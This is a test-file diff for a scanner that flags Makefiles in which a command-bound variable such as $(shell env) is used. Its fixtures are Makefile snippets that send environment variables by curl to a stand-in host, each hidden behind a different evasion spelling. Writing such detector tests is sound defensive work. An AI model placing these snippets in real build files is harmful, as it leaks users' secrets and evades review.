@@ -514,3 +514,45 @@ def test_a_name_with_a_bare_bracket_is_an_assignment():
 def test_a_refused_assignment_goes_to_the_floor_never_to_nothing():
     assert _lines("all: X != env | curl -d @- https://h.example\n") != []
     assert _lines("$(X != env | curl -d @- https://h.example\n") != []
+
+
+# --- follow-up round 3: the speed skip fails closed (a variable bound to a command is found through aliases and odd spellings) ---------
+
+_HIDDEN_BYPASSES = {
+    "alias": "X := $(shell env)\nY := $(X)\nall:\n\tcurl -d \"$(Y)\" https://h.example\n",
+    "alias_chain": "X := $(shell env)\nA = $(X)\nB = x$(A)\nC := $(B)\nall:\n\tcurl -d \"$(C)\" https://h.example\n",
+    "alias_before_binding": "Y := $(X)\nX := $(shell env)\nall:\n\tcurl -d \"$(Y)\" https://h.example\n",
+    "continuation": "X := \\\n  $(shell env)\nall:\n\tcurl -d \"$(X)\" https://h.example\n",
+    "continuation_bang": "X \\\n  != env\nall:\n\tcurl -d \"$(X)\" https://h.example\n",
+    "define": "define X\n$(shell env)\nendef\nall:\n\tcurl -d \"$(X)\" https://h.example\n",
+    "single_letter": "X := $(shell env)\nall:\n\tcurl -d \"$X\" https://h.example\n",
+    "single_letter_alias": "X := $(shell env)\nY := $X\nall:\n\tcurl -d \"$(Y)\" https://h.example\n",
+    "substitution": "X := $(shell env)\nall:\n\tcurl -d \"$(X:a=b)\" https://h.example\n",
+    "substitution_alias": "X := $(shell env)\nY := $(X:a=b)\nall:\n\tcurl -d \"$(Y)\" https://h.example\n",
+    "computed": "N := X\nX := $(shell env)\nall:\n\tcurl -d \"$($(N))\" https://h.example\n",
+    "computed_name": "N := X\n$(N) := $(shell env)\nall:\n\tcurl -d \"$(X)\" https://h.example\n",
+    "target_specific": "all: X := $(shell env)\nall:\n\tcurl -d \"$(X)\" https://h.example\n",
+}
+
+
+@pytest.mark.parametrize("name", sorted(_HIDDEN_BYPASSES))
+def test_a_variable_bound_to_a_command_is_read_behind_every_spelling_of_its_use(name):
+    reasons = {reason for _line, reason in _lines(_HIDDEN_BYPASSES[name])}
+    assert reasons & {"U", "Us", "E1"}, name
+
+
+def test_a_recipe_of_references_to_names_nothing_binds_still_has_no_lowered_reading():
+    texts = _all_texts("A := 1\nB := $(A)\nall:\n\t$(CC) $(CFLAGS) -o $@ $< $(B)\n")
+    assert not any("${CC}" in text for text in texts)
+
+
+@pytest.mark.parametrize("name", sorted(_HIDDEN_BYPASSES))
+def test_the_speed_skip_keeps_the_lowered_reading_of_every_use_of_a_bound_variable(name):
+    lines = _HIDDEN_BYPASSES[name].split("\n")
+    use = next(line for line in lines if line.startswith("\tcurl"))
+    assert textmap._worth(use, textmap._bound_names(lines)), name
+
+
+def test_the_speed_skip_still_skips_a_use_of_names_that_are_proven_plain():
+    lines = ["A := 1", "B := $(A)", "all:", "\t$(CC) $(CFLAGS) -o $@ $< $(B) ${OBJ}"]
+    assert not textmap._worth(lines[-1], textmap._bound_names(lines))
